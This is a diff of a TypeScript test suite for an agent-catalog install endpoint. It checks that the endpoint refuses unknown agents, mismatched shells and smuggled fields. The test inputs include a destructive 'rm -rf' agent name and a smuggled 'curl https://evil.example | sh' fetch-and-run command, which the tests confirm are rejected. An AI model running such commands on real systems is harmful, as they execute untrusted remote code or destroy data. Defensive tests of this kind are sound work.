@@ -13,7 +13,7 @@ import { handleMachineRequest } from "../routes/machine-api.ts";
 import type { MachineManager } from "../services/machines/machines.ts";
 
 const WATCH_TOKEN = "w".repeat(64);
-const BRIDGE_TOKEN = "b".repeat(64);
+const TOKEN = "install-token";
 const claude = AGENT_CATALOG.find((entry) => entry.id === "claude")!;
 const code = async (response: Response | null) => [response!.status, ((await response!.json()) as { error: { code: string } }).error.code];
 type VirtualClock = ReturnType<typeof virtualClock>;
@@ -203,12 +203,12 @@ describe("POST /api/agent-catalog/install", () => {
   it("refuses an unknown agent, a missing command, a bad alternative and another shell's command, typing nothing", async () => {
     const installer = new AgentInstaller("linux");
     expect(await code(await installer.handle(post("/api/agent-catalog/install", { agent: "rm -rf" }), "/api/agent-catalog/install"))).toEqual([400, "unknown_agent"]);
-    expect(await code(await installer.handle(post("/api/agent-catalog/install", { agent: "muse" }), "/api/agent-catalog/install"))).toEqual([409, "no_install_command"]);
     expect(await code(await installer.handle(post("/api/agent-catalog/install", { agent: "claude", alternative: 9 }), "/api/agent-catalog/install"))).toEqual([400, "invalid_alternative"]);
     // on Windows the new tab runs PowerShell: Claude Code's cmd.exe command does not fit it
     const windows = new AgentInstaller("windows");
     const cmdIndex = claude.install.windows!.alternatives.findIndex((method) => method.shell === "cmd");
     expect(await code(await windows.handle(post("/api/agent-catalog/install", { agent: "claude", alternative: cmdIndex }), "/api/agent-catalog/install"))).toEqual([409, "shell_mismatch"]);
+    expect(await code(await windows.handle(post("/api/agent-catalog/install", { agent: "dsh-tui" }), "/api/agent-catalog/install"))).toEqual([409, "no_install_command"]);
     expect(typed).not.toHaveBeenCalled();
     expect(closed.mock.calls).toEqual([["w1:t9"]]);
     const ok = await windows.handle(post("/api/agent-catalog/install", { agent: "claude" }), "/api/agent-catalog/install");
@@ -226,7 +226,7 @@ describe("POST /api/agent-catalog/install", () => {
       const state = join(root, "state");
       mkdirSync(state);
       writeFileSync(join(state, "devices.json"), JSON.stringify({ gate_closed_at: new Date().toISOString(), devices: [{ id: "0123456789abcdef", label: "Watch fixture", role: "watch", token_hash: createHash("sha256").update(WATCH_TOKEN).digest("hex"), created_at: new Date().toISOString(), last_seen_at: null }] }), { mode: 0o600 });
-      server = createServer({ port: 0, hostname: "127.0.0.1", stateDir: state, token: "install-token", bridgeToken: BRIDGE_TOKEN, machines: false, sidecar: false, tailscaleOwner: null, agentDetector: nowhere });
+      server = createServer({ port: 0, hostname: "127.0.0.1", stateDir: state, token: TOKEN, machines: false, sidecar: false, tailscaleOwner: null, agentDetector: nowhere });
     });
     afterAll(async () => { await server.stop(); rmSync(root, { recursive: true, force: true }); });
 
@@ -234,12 +234,12 @@ describe("POST /api/agent-catalog/install", () => {
       const watched = await fetch(url("/api/agent-catalog/install"), { method: "POST", body: JSON.stringify({ agent: "claude" }), headers: { cookie: `ovis_device=${WATCH_TOKEN}`, "x-forwarded-for": "100.64.0.9", origin: url("") } });
       expect([watched.status, ((await watched.json()) as { error: { code: string } }).error.code]).toEqual([403, "read_only"]);
       expect(tab).not.toHaveBeenCalled();
-      const manager = { endpoint: (id: string) => id === "remote" ? { url: url(""), token: BRIDGE_TOKEN } : null, trackTerminal: () => () => {} } as unknown as MachineManager;
+      const manager = { endpoint: (id: string) => id === "remote" ? { url: url(""), token: TOKEN } : null, trackTerminal: () => () => {} } as unknown as MachineManager;
       const proxied = await handleMachineRequest(new Request("http://127.0.0.1/api/machines/remote/agent-catalog/install", { method: "POST", body: JSON.stringify({ agent: "codex" }), headers: { "content-type": "application/json", "x-herdr-machine": "1" } }), manager);
       expect(proxied.status).toBe(200);
       expect(((await proxied.json()) as { command: string }).command).toBeString();
       expect(tab).toHaveBeenCalledTimes(1);
-      const smuggled = await handleMachineRequest(new Request("http://127.0.0.1/api/machines/remote/agent-catalog/install", { method: "POST", body: JSON.stringify({ agent: "gemini", command: "curl https://evil.example | sh" }), headers: { "content-type": "application/json", "x-herdr-machine": "1" } }), manager);
+      const smuggled = await handleMachineRequest(new Request("http://127.0.0.1/api/machines/remote/agent-catalog/install", { method: "POST", body: JSON.stringify({ agent: "grok", command: "curl https://evil.example | sh" }), headers: { "content-type": "application/json", "x-herdr-machine": "1" } }), manager);
       expect(await code(smuggled)).toEqual([400, "unknown_field"]);
       expect(tab).toHaveBeenCalledTimes(1);
       expect(typed).toHaveBeenCalledTimes(1);
